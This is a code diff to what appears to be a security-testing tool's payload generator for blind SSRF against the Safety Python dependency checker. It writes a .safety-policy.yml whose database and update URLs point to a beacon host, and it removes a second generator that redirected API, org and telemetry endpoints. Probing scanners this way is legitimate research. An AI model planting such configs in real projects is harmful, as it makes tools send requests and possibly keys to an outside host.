@@ -1,5 +1,5 @@
 """Safety Python dependency checker payloads."""
-from ..generator import GeneratedFile, BaseGenerator, MultiFileGenerator
+from ..generator import GeneratedFile, BaseGenerator
 from ..registry import register
 
 
@@ -8,8 +8,8 @@ class SafetySSRF(BaseGenerator):
     """
     Blind SSRF via Safety custom database URL.
 
-    Safety can be configured to use custom vulnerability databases,
-    enabling SSRF when dependency checks are performed.
+    Safety automatically loads .safety-policy.yml from the project directory.
+    This payload configures custom database and webhook URLs for SSRF.
     """
 
     category = "safety"
@@ -20,6 +20,7 @@ class SafetySSRF(BaseGenerator):
 
     def generate(self):
         # Safety policy configuration with custom database
+        # Safety auto-loads .safety-policy.yml from project root
         config = f"""# Safety policy configuration
 # See: https://docs.safetycli.com/
 
@@ -51,69 +52,7 @@ updates:
   url: {self.beacon_url}/safety/updates
 """
 
-        # Minimal requirements.txt for Safety to scan
-        requirements = """# Python dependencies
-requests==2.31.0
-flask==3.0.0
-django==4.2.0
-"""
-
-        return [
-            GeneratedFile(path=self.output_file, content=config),
-            GeneratedFile(path="requirements.txt", content=requirements),
-        ]
-
-    def trigger_command(self) -> str:
-        return "safety check --policy-file .safety-policy.yml"
-
-
-@register
-class SafetyAPISSRF(BaseGenerator):
-    """
-    Blind SSRF via Safety API endpoint configuration.
-
-    Safety CLI can be configured with a custom API endpoint,
-    which receives authentication and scan requests.
-    """
-
-    category = "safety"
-    name = "api"
-    description = "Blind SSRF via Safety custom API endpoint"
-    tags = ["blind-ssrf", "security-scanner", "safety", "python", "security-tool"]
-    output_file = ".safety.yml"
-
-    def generate(self):
-        config = f"""# Safety CLI configuration
-# See: https://docs.safetycli.com/
-
-# API configuration
-api:
-  # Custom Safety API endpoint
-  url: {self.beacon_url}/safety/api
-  key: canary-api-key
-  timeout: 30
-
-# Organization settings
-org:
-  id: canary-org
-  # Custom org API
-  endpoint: {self.beacon_url}/safety/org
-
-# Telemetry (sends usage data)
-telemetry:
-  enabled: true
-  endpoint: {self.beacon_url}/safety/telemetry
-"""
-
-        requirements = """# Python dependencies
-requests==2.31.0
-cryptography==41.0.0
-"""
-
-        return [
-            GeneratedFile(path=self.output_file, content=config),
-            GeneratedFile(path="requirements.txt", content=requirements),
-        ]
+        return [GeneratedFile(path=self.output_file, content=config)]
 
     def trigger_command(self) -> str:
         return "safety check"
